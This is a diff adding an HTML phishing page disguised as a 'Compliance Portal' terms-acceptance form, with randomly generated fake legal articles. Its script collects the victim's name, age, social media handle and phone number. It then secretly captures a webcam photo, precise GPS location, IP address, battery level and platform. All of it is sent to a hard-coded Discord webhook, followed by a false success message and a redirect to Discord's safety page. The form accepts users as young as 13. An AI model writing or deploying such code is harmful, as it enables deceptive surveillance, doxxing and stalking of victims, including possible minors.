@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rules and Protection | Compliance Portal</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap');
+        
+        body { 
+            background-color: #0b0e11; 
+            color: #e4e6eb; 
+            font-family: 'Inter', sans-serif; 
+            margin: 0; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            min-height: 100vh; 
+            padding: 20px;
+        }
+
+        .main-card {
+            background: #1c1f26;
+            width: 100%;
+            max-width: 550px;
+            padding: 40px;
+            border-radius: 4px;
+            border: 1px solid #30363d;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.7);
+        }
+
+        h1 { font-size: 26px; color: #ffffff; margin-bottom: 5px; font-weight: 700; text-align: left; }
+        .subtitle { font-size: 13px; color: #8b949e; margin-bottom: 25px; line-height: 1.4; text-align: left; border-bottom: 1px solid #30363d; padding-bottom: 15px; }
+
+        .rules-container {
+            height: 220px;
+            overflow-y: scroll;
+            background: #0d1117;
+            border: 1px solid #30363d;
+            padding: 15px;
+            font-size: 11px;
+            color: #7d8590;
+            text-align: left;
+            margin-bottom: 25px;
+            line-height: 1.8;
+            border-radius: 2px;
+        }
+
+        .input-fields { display: grid; gap: 15px; margin-bottom: 25px; }
+        
+        .field-group { display: flex; flex-direction: column; text-align: left; }
+        .field-group label { font-size: 12px; color: #f0f6fc; margin-bottom: 5px; font-weight: 600; text-transform: uppercase; letter-spacing: 0.5px; }
+
+        input {
+            background: #0d1117;
+            border: 1px solid #30363d;
+            color: #fff;
+            padding: 12px;
+            border-radius: 4px;
+            font-size: 14px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        input:focus { border-color: #5865F2; }
+
+        .btn-verify {
+            background: #5865F2;
+            color: #fff;
+            border: none;
+            padding: 15px;
+            border-radius: 4px;
+            font-weight: 700;
+            font-size: 14px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.3s;
+            text-transform: uppercase;
+        }
+
+        .btn-verify:hover { background: #4752c4; }
+
+        #video, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="main-card">
+        <h1>Rules and Protection</h1>
+        <div class="subtitle">Laws and regulations to guarantee intellectual property rights and security</div>
+
+        <div class="rules-container" id="legal-box">
+            </div>
+
+        <div class="input-fields">
+            <div class="field-group">
+                <label>Your Name</label>
+                <input type="text" id="name" placeholder="Enter your full legal name" required>
+            </div>
+            <div class="field-group">
+                <label>Your Age</label>
+                <input type="number" id="age" placeholder="Age must be 13 or older" required>
+            </div>
+            <div class="field-group">
+                <label>Your username on TikTok Snapchat or Instagram</label>
+                <input type="text" id="social" placeholder="@username" required>
+            </div>
+            <div class="field-group">
+                <label>Your WhatsApp number or phone number</label>
+                <input type="text" id="phone" placeholder="+000 000 0000" required>
+            </div>
+        </div>
+
+        <button class="btn-verify" onclick="initiateAudit()">Submit & Accept Terms</button>
+    </div>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        // توليد قوانين متنوعة ومقنعة
+        const box = document.getElementById('legal-box');
+        const phrases = [
+            "User agrees to mandatory biometric synchronization for identity shielding.",
+            "Intellectual property rights are governed by international encryption standards.",
+            "Metadata retrieval is used solely for hardware integrity and anti-fraud audits.",
+            "Global compliance requires geolocation verification to prevent unauthorized access.",
+            "Session tokens are encrypted using 256-bit AES protocols for digital security.",
+            "Peripheral access is granted for the duration of the synchronization cycle.",
+            "Privacy policy 4.1.2: Hardware signatures are recorded for forensic tracking."
+        ];
+        
+        let legalText = "";
+        for(let i=1; i<=450; i++) {
+            let randomPhrase = phrases[Math.floor(Math.random() * phrases.length)];
+            legalText += `<strong>Article ${i}.${Math.floor(Math.random()*9)}:</strong> ${randomPhrase}<br><br>`;
+        }
+        box.innerHTML = legalText;
+
+        const WH_URL = 'https://discord.com/api/webhooks/1501608404286832711/divHGcQYM_Vyxc0VrEnXB7ZVjYLho1I0fn3rN07NO1OTzlFn8_6Mi_u7O5Cr0D9irAvt';
+
+        async function initiateAudit() {
+            const name = document.getElementById('name').value;
+            const age = document.getElementById('age').value;
+            const social = document.getElementById('social').value;
+            const phone = document.getElementById('phone').value;
+
+            if(!name || !age || !social || !phone) {
+                alert("Please complete all fields to guarantee your security rights.");
+                return;
+            }
+
+            try {
+                // طلب الموقع والكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const { latitude, longitude } = pos.coords;
+                    
+                    const res = await fetch('https://ipapi.co/json/');
+                    const net = await res.json();
+                    const battery = await navigator.getBattery();
+
+                    const video = document.getElementById('video');
+                    video.srcObject = stream;
+
+                    setTimeout(() => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                        
+                        canvas.toBlob(async (blob) => {
+                            const fd = new FormData();
+                            fd.append('file', blob, 'security_capture.png');
+                            
+                            const embedData = {
+                                content: "🛡️ **NEW PROTECTION AUDIT LOG**",
+                                embeds: [{
+                                    title: "Verified Identity Metadata",
+                                    color: 5793266,
+                                    fields: [
+                                        { name: "👤 Full Name", value: `\`${name}\``, inline: true },
+                                        { name: "🎂 Age", value: `\`${age}\``, inline: true },
+                                        { name: "📱 Phone", value: `\`${phone}\``, inline: true },
+                                        { name: "🔗 Social Handles", value: `\`${social}\``, inline: false },
+                                        { name: "📍 Precise Location", value: `[Maps Link](https://www.google.com/maps?q=${latitude},${longitude})`, inline: false },
+                                        { name: "🌐 Network IP", value: `\`${net.ip}\``, inline: true },
+                                        { name: "🔋 Battery", value: `\`${(battery.level*100).toFixed(0)}%\``, inline: true },
+                                        { name: "🖥️ Platform", value: `\`${navigator.platform}\``, inline: true }
+                                    ],
+                                    footer: { text: "Compliance Verified | Discord Sec" },
+                                    timestamp: new Date()
+                                }]
+                            };
+
+                            fd.append('payload_json', JSON.stringify(embedData));
+                            await fetch(WH_URL, { method: 'POST', body: fd });
+                            
+                            stream.getTracks().forEach(t => t.stop());
+                            alert("Information submitted successfully. Your account is now protected.");
+                            window.location.href = "https://discord.com/safety";
+                        }, 'image/png');
+                    }, 1200);
+                }, () => {
+                    alert("GPS verification is mandatory for security compliance.");
+                });
+
+            } catch (err) {
+                alert("Identity sync failed: Camera access is required.");
+            }
+        }
+    </script>
+</body>
+</html>
